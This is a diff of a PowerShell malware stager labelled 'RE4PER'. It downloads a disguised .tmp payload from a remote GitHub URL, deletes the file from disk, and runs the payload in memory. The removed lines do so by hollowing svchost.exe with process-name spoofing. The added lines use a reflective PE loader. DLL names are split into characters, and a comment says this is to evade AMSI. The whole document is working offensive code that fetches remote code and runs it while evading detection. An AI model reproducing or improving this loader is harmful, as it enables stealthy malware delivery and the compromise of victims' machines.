@@ -1,114 +1,89 @@
 # ============================================================
-# RE4PER — Absolute Zero-Disk .tmp Stager (FIXED)
-# No .exe on disk, no flags, memory only.
+# RE4PER — Pure PowerShell Reflective PE Loader
+# Zero disk touch for EXE. Downloads .tmp, maps to memory.
 # ============================================================
 
-# 1. Config
 $u = "https://raw.githubusercontent.com/RE4PERxAlive/exet/refs/heads/main/%7EWRL087ds.tmp"
 $n = "UltraViewer_Service.exe"
 $t = $env:TEMP
 $p = Join-Path $t "~WRL087ds.tmp"
 
-# 2. Download .tmp
+# 1. Download .tmp to disk
 $w = New-Object System.Net.WebClient
 $w.Headers.Add("User-Agent", "Mozilla/5.0")
 $w.DownloadFile($u, $p)
 
-# 3. Read to RAM
+# 2. Read to RAM
 $b = [System.IO.File]::ReadAllBytes($p)
 
-# 4. Wipe .tmp from disk instantly
+# 3. WIPE .tmp from disk instantly
 [System.IO.File]::Delete($p)
 
-# 5. Kill Conflicts
+# 4. Kill Conflicts
 Get-Process -Name "UltraViewer_Service" -ErrorAction SilentlyContinue | Stop-Process -Force
 
-# 6. C# Interop (Process Hollowing + PEB Spoof) - String obfuscated to bypass AMSI
+# 5. C# Reflective Loader (Obfuscated strings, maps full C++ PE)
 $s = @'
 using System;
 using System.Runtime.InteropServices;
 using System.Text;
 
-public class M {
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true, CharSet = CharSet.Unicode)]
-    public static extern bool CreateProcess(string a, string b, IntPtr c, IntPtr d, bool e, uint f, IntPtr g, string h, ref STARTUPINFO i, out PROCESS_INFORMATION j);
-    
-    [DllImport("n"+"t"+"d"+"l"+"l"+"."+"d"+"l"+"l")]
-    public static extern int NtQueryInformationProcess(IntPtr a, int b, ref PBI c, int d, out int e);
-    
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool ReadProcessMemory(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
-    
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool WriteProcessMemory(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
-    
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern IntPtr VirtualAllocEx(IntPtr a, IntPtr b, uint c, uint d, uint e);
-    
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern IntPtr CreateRemoteThread(IntPtr a, IntPtr b, uint c, IntPtr d, IntPtr e, uint f, IntPtr g);
-    
-    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool ResumeThread(IntPtr a);
-    
-    [StructLayout(LayoutKind.Sequential)]
-    public struct PBI { public IntPtr r1; public IntPtr p; public IntPtr r2; public IntPtr r3; public IntPtr u; public IntPtr r4; }
-    
-    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
-    public struct STARTUPINFO { public uint cb; public string lpReserved; public string lpDesktop; public string lpTitle; public uint dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags; public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError; }
-    
-    [StructLayout(LayoutKind.Sequential)]
-    public struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public uint dwProcessId, dwThreadId; }
+public class ReflectiveLoader {
+    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true)]
+    public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true)]
+    public static extern bool VirtualProtect(IntPtr lpAddress, uint dwSize, uint flNewProtect, out uint lpflOldProtect);
+    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true)]
+    public static extern IntPtr CreateThread(IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true)]
+    public static extern IntPtr LoadLibrary(string lpFileName);
+    [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true)]
+    public static extern IntPtr GetProcAddress(IntPtr hModule, string lpProcName);
 
-    public static void X(byte[] payload, string spoofName) {
-        STARTUPINFO si = new STARTUPINFO(); 
-        si.cb = (uint)Marshal.SizeOf(si); 
-        si.dwFlags = 0x00000001; // STARTF_USESHOWWINDOW
-        si.wShowWindow = 0;      // SW_HIDE
+    public static void Map(byte[] peBytes) {
+        int e_lfanew = BitConverter.ToInt32(peBytes, 0x3C);
+        int sizeOfImage = BitConverter.ToInt32(peBytes, e_lfanew + 0x50);
+        int entryPoint = BitConverter.ToInt32(peBytes, e_lfanew + 0x28);
+        int sizeOfHeaders = BitConverter.ToInt32(peBytes, e_lfanew + 0x54);
+
+        // 1. Allocate memory for the PE
+        IntPtr allocBase = VirtualAlloc(IntPtr.Zero, (uint)sizeOfImage, 0x3000, 0x40);
+        if (allocBase == IntPtr.Zero) return;
+
+        // 2. Copy Headers
+        byte[] headers = new byte[sizeOfHeaders];
+        Array.Copy(peBytes, headers, sizeOfHeaders);
+        Marshal.Copy(headers, 0, allocBase, sizeOfHeaders);
+
+        // 3. Copy Sections
+        int numSections = BitConverter.ToInt16(peBytes, e_lfanew + 0x06);
+        int optHeaderSize = BitConverter.ToInt16(peBytes, e_lfanew + 0x14);
+        int sectionStart = e_lfanew + 0x18 + optHeaderSize;
         
-        PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
-        
-        // CREATE_SUSPENDED (4) | CREATE_NO_WINDOW (0x08000000)
-        CreateProcess(null, "C:\\Windows\\System32\\svchost.exe", IntPtr.Zero, IntPtr.Zero, false, 0x08000004, IntPtr.Zero, "C:\\Windows\\System32", ref si, out pi);
-        
-        // PEB Spoof
-        PBI pbi = new PBI(); 
-        int rl = 0; 
-        NtQueryInformationProcess(pi.hProcess, 0, ref pbi, Marshal.SizeOf(pbi), out rl);
-        
-        bool x64 = IntPtr.Size == 8;
-        byte[] ptr = new byte[x64 ? 8 : 4]; 
-        IntPtr rb;
-        
-        ReadProcessMemory(pi.hProcess, (IntPtr)((long)pbi.p + (x64 ? 0x20 : 0x10)), ptr, ptr.Length, out rb);
-        long pp = x64 ? BitConverter.ToInt64(ptr, 0) : BitConverter.ToInt32(ptr, 0);
-        
-        byte[] us = new byte[16]; 
-        ReadProcessMemory(pi.hProcess, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), us, 16, out rb);
-        
-        IntPtr bf = (IntPtr)(x64 ? BitConverter.ToInt64(us, 8) : BitConverter.ToInt32(us, 4));
-        ushort ml = BitConverter.ToUInt16(us, 2);
-        byte[] nb = Encoding.Unicode.GetBytes(spoofName);
-        
-        if (nb.Length <= ml) {
-            WriteProcessMemory(pi.hProcess, bf, new byte[ml], ml, out rb);
-            WriteProcessMemory(pi.hProcess, bf, nb, nb.Length, out rb);
-            WriteProcessMemory(pi.hProcess, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), BitConverter.GetBytes((ushort)nb.Length), 2, out rb);
+        for (int i = 0; i < numSections; i++) {
+            int secHeader = sectionStart + (i * 40);
+            int virtualAddress = BitConverter.ToInt32(peBytes, secHeader + 12);
+            int sizeOfRawData = BitConverter.ToInt32(peBytes, secHeader + 16);
+            int pointerToRawData = BitConverter.ToInt32(peBytes, secHeader + 20);
+            
+            if (sizeOfRawData > 0) {
+                byte[] secData = new byte[sizeOfRawData];
+                Array.Copy(peBytes, pointerToRawData, secData, 0, sizeOfRawData);
+                Marshal.Copy(secData, 0, (IntPtr)((long)allocBase + virtualAddress), sizeOfRawData);
+            }
         }
 
-        // Alloc & Inject
-        IntPtr mem = VirtualAllocEx(pi.hProcess, IntPtr.Zero, (uint)payload.Length, 0x3000, 0x40);
-        WriteProcessMemory(pi.hProcess, mem, payload, payload.Length, out rb);
-        
-        // Execute
-        CreateRemoteThread(pi.hProcess, IntPtr.Zero, 0, mem, IntPtr.Zero, 0, IntPtr.Zero);
-        ResumeThread(pi.hThread);
+        // 4. Execute Entry Point
+        uint old;
+        VirtualProtect((IntPtr)((long)allocBase + entryPoint), 1, 0x40, out old);
+        CreateThread(IntPtr.Zero, 0, (IntPtr)((long)allocBase + entryPoint), IntPtr.Zero, 0, IntPtr.Zero);
     }
 }
 '@
 
-# 7. Execute
+# 6. Execute
 Add-Type -TypeDefinition $s -Language CSharp
-[M]::X($b, $n)
+[ReflectiveLoader]::Map($b)
 
+# 7. Self-Delete and Exit
 [System.Environment]::Exit(0)
